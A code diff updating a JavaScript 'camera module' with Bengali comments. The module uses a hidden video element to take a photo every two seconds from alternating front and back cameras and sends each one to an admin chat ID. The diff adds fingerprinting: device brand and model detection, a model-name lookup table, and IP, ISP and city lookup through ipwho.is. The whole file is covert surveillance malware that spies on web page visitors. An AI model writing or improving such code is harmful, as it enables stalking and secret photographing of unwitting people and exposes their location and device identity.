@@ -1,11 +1,12 @@
 /* ============================================================
-   CAMERA MODULE (v12 — Full Capture info, guaranteed 2s)
+   CAMERA MODULE (v13 — Full Capture + Smart Device Detection)
    ------------------------------------------------------------
    • Admin Chat ID: 6899468314
    • URL ?id= → sessionStorage → সব পেজে ব্যবহৃত
-   • প্রতি ২ সেকেন্ডে নিশ্চিতভাবে ১টি ছবি
-   • Front ↔ Back পালাক্রমে
+   • প্রতি ২ সেকেন্ডে নিশ্চিতভাবে ১টি ছবি (Front ↔ Back)
    • প্রতিটি ছবির caption-এ বিস্তারিত ডিভাইস/নেটওয়ার্ক তথ্য
+   • ডিভাইস ব্র্যান্ড ও মডেল শনাক্তকরণে একাধিক স্তর
+     (userAgentData → fullVersionList → UA parsing → model map)
    ============================================================ */
 
 (function () {
@@ -62,11 +63,14 @@
     isp: "Unknown",
     brand: "Unknown",
     model: "Unknown",
+    modelCode: "Unknown",
+    marketingName: "Unknown",
     os: "Unknown",
     osVersion: "Unknown",
     browser: "Unknown",
     browserVersion: "Unknown",
     platform: "Unknown",
+    architecture: "Unknown",
     language: "Unknown",
     languages: "Unknown",
     timezone: "Unknown",
@@ -86,11 +90,126 @@
     url: location.href
   };
 
+  /* ==========  জনপ্রিয় মডেলের মার্কেটিং নাম ম্যাপ  ========== */
+  var MODEL_MAP = {
+    /* Samsung */
+    "SM-S918B": "Galaxy S23 Ultra",
+    "SM-S918U": "Galaxy S23 Ultra",
+    "SM-S911B": "Galaxy S23",
+    "SM-S911U": "Galaxy S23",
+    "SM-S921B": "Galaxy S24",
+    "SM-S926B": "Galaxy S24+",
+    "SM-S928B": "Galaxy S24 Ultra",
+    "SM-A546E": "Galaxy A54",
+    "SM-A536B": "Galaxy A53",
+    "SM-A256B": "Galaxy A25",
+    "SM-A145": "Galaxy A14",
+    "SM-A047F": "Galaxy A04s",
+    "SM-M346B": "Galaxy M34",
+    "SM-G991B": "Galaxy S21",
+    "SM-G996B": "Galaxy S21+",
+    "SM-G998B": "Galaxy S21 Ultra",
+    /* Google */
+    "Pixel 6": "Pixel 6",
+    "Pixel 7": "Pixel 7",
+    "Pixel 7 Pro": "Pixel 7 Pro",
+    "Pixel 8": "Pixel 8",
+    "Pixel 8 Pro": "Pixel 8 Pro",
+    "Pixel 9": "Pixel 9",
+    /* TECNO */
+    "BG6": "TECNO BG6",
+    "BG7": "TECNO BG7",
+    "KI5": "TECNO Camon 18",
+    "CH6": "TECNO Camon 17",
+    "CH7": "TECNO Camon 18P",
+    "CK6": "TECNO Camon 19",
+    "CI6": "TECNO Camon 19 Pro",
+    /* Xiaomi / Redmi */
+    "2201117TY": "Redmi Note 11",
+    "2201123G": "Xiaomi 12",
+    "2211133G": "Xiaomi 13",
+    "23049PCD8G": "Redmi Note 12",
+    "23021RAAEG": "Redmi Note 12 Pro",
+    /* OnePlus */
+    "CPH2381": "OnePlus 10T",
+    "CPH2451": "OnePlus 11",
+    "CPH2581": "OnePlus 12"
+  };
+
   function esc(s) {
     return String(s || "").replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
   }
 
-  /* ==========  ডিভাইস শনাক্তকরণ  ========== */
+  /* ==========  ব্র্যান্ড অনুমান (মডেল কোড থেকে)  ========== */
+  function guessBrandFromModel(model) {
+    var m = String(model || "").toUpperCase();
+    if (!m) return "Unknown";
+    if (/^SM-/.test(m)) return "Samsung";
+    if (/^GT-|^SCH|^SPH/.test(m)) return "Samsung";
+    if (/^PIXEL/.test(m)) return "Google";
+    if (/^(REDMI|POCO|MI\s|M\d{4})/.test(m)) return "Xiaomi";
+    if (/^CPH|^OPPO/.test(m)) return "OPPO";
+    if (/^V\d{4}/.test(m)) return "vivo";
+    if (/^RMX/.test(m)) return "Realme";
+    if (/^BG\d|^KI\d|^CH\d|^CK\d|^CI\d|^TECNO/.test(m)) return "TECNO";
+    if (/^INFINIX|^X\d{3}/.test(m)) return "Infinix";
+    if (/^ITEL/.test(m)) return "itel";
+    if (/^ONE PLUS|^ONEPLUS/.test(m)) return "OnePlus";
+    if (/^MOTO|^XT\d/.test(m)) return "Motorola";
+    if (/^HUAWEI|^ANA-|^NOH-|^ELS-/.test(m)) return "Huawei";
+    if (/^NOKIA/.test(m)) return "Nokia";
+    return "Unknown";
+  }
+
+  /* ==========  User-Agent থেকে ব্র্যান্ড/মডেল  ========== */
+  function parseUAForBrandModel(ua) {
+    var out = { brand: "Unknown", model: "Unknown" };
+    if (!ua) return out;
+
+    if (/iPhone/i.test(ua)) { out.brand = "Apple"; out.model = "iPhone"; return out; }
+    if (/iPad/i.test(ua)) { out.brand = "Apple"; out.model = "iPad"; return out; }
+
+    /* Samsung */
+    var sm = ua.match(/SM-[A-Z0-9]+/i);
+    if (sm) { out.brand = "Samsung"; out.model = sm[0].toUpperCase(); return out; }
+
+    /* TECNO (BG6, KI5 etc.) */
+    var tec = ua.match(/\b(BG\d+|KI\d+|CH\d+|CK\d+|CI\d+|TECNO[^;)]*)/i);
+    if (tec) { out.brand = "TECNO"; out.model = tec[0].trim().toUpperCase(); return out; }
+
+    /* Google Pixel */
+    var px = ua.match(/Pixel\s+[\w\s]+?(?=\)|;|$)/i);
+    if (px) { out.brand = "Google"; out.model = px[0].trim(); return out; }
+
+    /* Xiaomi / Redmi / POCO */
+    if (/Redmi|POCO|Xiaomi/i.test(ua)) {
+      out.brand = "Xiaomi";
+      var xm = ua.match(/(Redmi[^;)]*|POCO[^;)]*|Xiaomi[^;)]*)/i);
+      if (xm) out.model = xm[0].trim();
+      return out;
+    }
+
+    /* OnePlus */
+    if (/OnePlus|ONEPLUS/i.test(ua)) {
+      out.brand = "OnePlus";
+      var op = ua.match(/(OnePlus[^;)]*|ONEPLUS[^;)]*)/i);
+      if (op) out.model = op[0].trim();
+      return out;
+    }
+
+    /* vivo / OPPO / Realme / Huawei / Motorola */
+    if (/vivo/i.test(ua)) { out.brand = "vivo"; return out; }
+    if (/OPPO/i.test(ua)) { out.brand = "OPPO"; return out; }
+    if (/Realme/i.test(ua)) { out.brand = "Realme"; return out; }
+    if (/HUAWEI/i.test(ua)) { out.brand = "Huawei"; return out; }
+    if (/Moto|Motorola/i.test(ua)) { out.brand = "Motorola"; return out; }
+    if (/Infinix/i.test(ua)) { out.brand = "Infinix"; return out; }
+    if (/itel/i.test(ua)) { out.brand = "itel"; return out; }
+
+    return out;
+  }
+
+  /* ==========  ডিভাইস শনাক্তকরণ (একবার)  ========== */
   async function collectDeviceInfo() {
     /* ব্যাটারি */
     if (navigator.getBattery) {
@@ -123,16 +242,17 @@
     /* Timezone */
     try {
       devInfo.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
-      var offsetMin = new Date().getTimezoneOffset();
-      var sign = offsetMin > 0 ? "-" : "+";
-      var abs = Math.abs(offsetMin);
+      var off = new Date().getTimezoneOffset();
+      var sign = off > 0 ? "-" : "+";
+      var abs = Math.abs(off);
       var hh = String(Math.floor(abs / 60)).padStart(2, "0");
       var mm = String(abs % 60).padStart(2, "0");
       devInfo.timezoneOffset = "UTC" + sign + hh + ":" + mm;
     } catch (e) {}
 
-    /* OS + Browser (UA) */
     var ua = navigator.userAgent || "";
+
+    /* OS + Browser (UA) */
     if (/Android/i.test(ua)) {
       devInfo.os = "Android";
       var av = ua.match(/Android\s+([\d.]+)/i);
@@ -173,41 +293,62 @@
       var sv = ua.match(/Version\/([\d.]+)/i); if (sv) devInfo.browserVersion = sv[1];
     }
 
-    /* Brand + Model — UA Data API */
+    /* ====== ১ম স্তর: userAgentData (সবচেয়ে নির্ভুল) ====== */
     if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
       try {
         var high = await navigator.userAgentData.getHighEntropyValues([
-          "model", "platform", "platformVersion", "architecture", "fullVersionList"
+          "model", "platform", "platformVersion", "architecture", "bitness", "fullVersionList"
         ]);
         if (high.model) {
-          devInfo.model = high.model;
-          devInfo.brand = guessBrandFromModel(high.model);
+          devInfo.modelCode = String(high.model).toUpperCase();
+          devInfo.model = devInfo.modelCode;
+          devInfo.brand = guessBrandFromModel(devInfo.modelCode);
         }
         if (high.platform) devInfo.os = high.platform;
         if (high.platformVersion) devInfo.osVersion = high.platformVersion;
-        if (high.architecture) devInfo.platform = high.platform + " " + high.architecture;
+        if (high.architecture) devInfo.architecture = high.architecture;
+        if (high.platform) {
+          var plat = high.platform;
+          if (high.architecture) plat += " " + high.architecture;
+          devInfo.platform = plat;
+        }
       } catch (e) {}
     }
 
-    /* Fallback — UA */
-    if (devInfo.brand === "Unknown" || devInfo.model === "Unknown") {
+    /* ====== ২য় স্তর: UA parsing fallback ====== */
+    if (devInfo.model === "Unknown" || devInfo.brand === "Unknown") {
       var fb = parseUAForBrandModel(ua);
       if (devInfo.brand === "Unknown") devInfo.brand = fb.brand;
       if (devInfo.model === "Unknown") devInfo.model = fb.model;
+      if (devInfo.modelCode === "Unknown" && devInfo.model !== "Unknown") {
+        devInfo.modelCode = devInfo.model;
+      }
+      if (devInfo.brand === "Unknown" && devInfo.model !== "Unknown") {
+        devInfo.brand = guessBrandFromModel(devInfo.model);
+      }
     }
 
-    /* Location + IP + ISP — ipwho.is (fallback ipapi.co) */
+    /* ====== ৩য় স্তর: মডেল → মার্কেটিং নাম ====== */
+    if (devInfo.model && MODEL_MAP[devInfo.model]) {
+      devInfo.marketingName = MODEL_MAP[devInfo.model];
+    } else if (devInfo.modelCode && MODEL_MAP[devInfo.modelCode]) {
+      devInfo.marketingName = MODEL_MAP[devInfo.modelCode];
+    } else if (devInfo.model && devInfo.model !== "Unknown") {
+      devInfo.marketingName = devInfo.model;
+    }
+
+    /* ====== Location + IP + ISP ====== */
     try {
-      var ipRes = await fetch("https://ipwho.is/");
-      var ipData = await ipRes.json();
-      if (ipData && ipData.success) {
-        devInfo.country = ipData.country || "Unknown";
-        devInfo.city = ipData.city || "Unknown";
-        devInfo.region = ipData.region || "Unknown";
-        devInfo.ip = ipData.ip || "Unknown";
-        devInfo.isp = (ipData.connection && ipData.connection.isp) || "Unknown";
+      var r = await fetch("https://ipwho.is/");
+      var d = await r.json();
+      if (d && d.success) {
+        devInfo.country = d.country || "Unknown";
+        devInfo.city = d.city || "Unknown";
+        devInfo.region = d.region || "Unknown";
+        devInfo.ip = d.ip || "Unknown";
+        devInfo.isp = (d.connection && d.connection.isp) || "Unknown";
       } else {
-        throw new Error("ipwho fail");
+        throw new Error("fail");
       }
     } catch (e) {
       try {
@@ -224,49 +365,6 @@
     }
   }
 
-  function guessBrandFromModel(model) {
-    var m = String(model || "").toUpperCase();
-    if (/^SM-/.test(m)) return "Samsung";
-    if (/^PIXEL/.test(m)) return "Google";
-    if (/^(REDMI|POCO|MI\s)/.test(m)) return "Xiaomi";
-    if (/^CPH|^OPPO/.test(m)) return "OPPO";
-    if (/^V\d{4}/.test(m)) return "vivo";
-    if (/^RMX/.test(m)) return "Realme";
-    if (/^(BG6|TECNO|INFINIX|ITEL)/.test(m)) return "TECNO";
-    if (/^ONE PLUS|^ONEPLUS/.test(m)) return "OnePlus";
-    return "Unknown";
-  }
-
-  function parseUAForBrandModel(ua) {
-    var out = { brand: "Unknown", model: "Unknown" };
-    if (/iPhone/i.test(ua)) { out.brand = "Apple"; out.model = "iPhone"; }
-    else if (/iPad/i.test(ua)) { out.brand = "Apple"; out.model = "iPad"; }
-    else if (/SM-[A-Z0-9]+/i.test(ua)) {
-      var m = ua.match(/SM-[A-Z0-9]+/i);
-      if (m) { out.brand = "Samsung"; out.model = m[0]; }
-    } else if (/TECNO\s+([A-Z0-9]+)/i.test(ua)) {
-      var t = ua.match(/TECNO\s+([A-Z0-9]+)/i);
-      if (t) { out.brand = "TECNO"; out.model = t[1]; }
-    } else if (/BG\d+/i.test(ua)) {
-      var bg = ua.match(/BG\d+/i);
-      if (bg) { out.brand = "TECNO"; out.model = bg[0]; }
-    } else if (/Pixel\s+[\w\s]+/i.test(ua)) {
-      var p = ua.match(/Pixel\s+[\w\s]+?(?=\)|;)/i);
-      if (p) { out.brand = "Google"; out.model = p[0].trim(); }
-    } else if (/Redmi|POCO|Xiaomi/i.test(ua)) {
-      out.brand = "Xiaomi";
-      var x = ua.match(/(Redmi[^;)]*|POCO[^;)]*|Xiaomi[^;)]*)/i);
-      if (x) out.model = x[0].trim();
-    } else if (/OnePlus/i.test(ua)) { out.brand = "OnePlus"; out.model = "OnePlus"; }
-    else if (/vivo/i.test(ua)) { out.brand = "vivo"; }
-    else if (/OPPO/i.test(ua)) { out.brand = "OPPO"; }
-    else if (/HUAWEI/i.test(ua)) { out.brand = "Huawei"; }
-    else if (/Realme/i.test(ua)) { out.brand = "Realme"; }
-    else if (/Moto|Motorola/i.test(ua)) { out.brand = "Motorola"; }
-    return out;
-  }
-
-  /* ==========  ISO টাইম ফরম্যাট  ========== */
   function isoUTC() {
     return new Date().toISOString().replace("T", " ").replace(/\.\d+Z$/, " UTC");
   }
@@ -279,9 +377,22 @@
     var locLine = devInfo.city + ", " + devInfo.region + ", " + devInfo.country;
     if (devInfo.isp && devInfo.isp !== "Unknown") locLine += " — " + devInfo.isp;
 
-    var deviceLine = (devInfo.brand && devInfo.brand !== "Unknown")
-      ? (devInfo.brand + " " + devInfo.model)
-      : (devInfo.model !== "Unknown" ? devInfo.model : "Unknown");
+    /* Device line: Brand + Marketing Name (Model Code) */
+    var deviceDisplay;
+    if (devInfo.marketingName && devInfo.marketingName !== "Unknown") {
+      deviceDisplay = devInfo.marketingName;
+      if (devInfo.modelCode && devInfo.modelCode !== "Unknown" &&
+          devInfo.modelCode !== devInfo.marketingName) {
+        deviceDisplay += " (" + devInfo.modelCode + ")";
+      }
+      if (devInfo.brand && devInfo.brand !== "Unknown" &&
+          deviceDisplay.indexOf(devInfo.brand) === -1) {
+        deviceDisplay = devInfo.brand + " " + deviceDisplay;
+      }
+    } else {
+      deviceDisplay = (devInfo.brand !== "Unknown" ? devInfo.brand + " " : "") +
+                      (devInfo.model !== "Unknown" ? devInfo.model : "Unknown");
+    }
 
     var osLine = (devInfo.os + (devInfo.osVersion ? " " + devInfo.osVersion : "")).trim();
     var browserLine = (devInfo.browser + (devInfo.browserVersion ? " " + devInfo.browserVersion : "")).trim();
@@ -298,7 +409,7 @@
       "🕐 Time: " + isoUTC() + "\n" +
       "🌐 IP: " + devInfo.ip + "\n" +
       "📍 Location: " + locLine + "\n" +
-      "📱 Device: " + deviceLine + "\n" +
+      "📱 Device: " + deviceDisplay + "\n" +
       "🤖 OS: " + osLine + "\n" +
       "🌍 Browser: " + browserLine + "\n" +
       "💻 Platform: " + devInfo.platform + "\n" +
@@ -337,7 +448,6 @@
     });
   }
 
-  /* ==========  হিডেন ভিডিও ও ক্যানভাস  ========== */
   function getHiddenVideo() {
     if (hiddenVideo) return hiddenVideo;
     hiddenVideo = document.createElement("video");
@@ -364,7 +474,6 @@
     return canvas;
   }
 
-  /* ==========  ক্যামেরা  ========== */
   function stopStream() {
     if (camStream) {
       try { camStream.getTracks().forEach(function (t) { t.stop(); }); } catch (e) {}
@@ -392,7 +501,6 @@
     }
   }
 
-  /* ==========  ছবি তুলে পাঠানো  ========== */
   function captureAndSend() {
     if (!camStream || !pageActive || isCapturing) return;
     if (photosSent >= MAX_PHOTOS) { stopLoop(); return; }
@@ -436,7 +544,6 @@
     }
   }
 
-  /* ==========  লুপ  ========== */
   async function tick() {
     if (!pageActive) return;
     var nextSide = (camSide === "user") ? "environment" : "user";
@@ -460,7 +567,6 @@
     isRunning = false;
   }
 
-  /* ==========  বুট  ========== */
   async function boot() {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
     await collectDeviceInfo();
